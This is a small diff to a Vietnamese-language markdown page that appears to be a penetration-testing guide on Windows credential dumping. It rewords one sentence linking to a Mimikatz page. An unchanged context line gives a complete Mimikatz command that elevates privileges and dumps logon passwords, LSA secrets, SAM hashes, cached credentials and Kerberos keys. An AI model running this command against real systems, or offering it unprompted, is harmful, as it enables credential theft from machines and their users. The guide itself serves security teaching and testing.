@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Tìm hiểu thêm về những việc Mimikatz có thể làm trên** [**trang này**](credentials-mimikatz.md).
+**Tìm hiểu những việc khác mà Mimikatz có thể làm trên** [**trang này**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
